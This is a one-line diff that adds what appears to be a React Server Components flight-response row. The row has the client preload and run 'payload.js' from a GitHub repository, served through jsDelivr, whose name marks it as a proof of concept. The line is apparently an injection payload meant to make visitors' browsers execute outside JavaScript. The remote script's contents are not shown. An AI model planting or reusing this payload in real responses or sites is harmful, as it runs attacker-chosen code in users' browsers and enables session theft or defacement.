@@ -1,0 +1,1 @@
+0:HX["https://cdn.jsdelivr.net/gh/CyberBeast010/gc-rsc-poc@main/payload.js",{}]
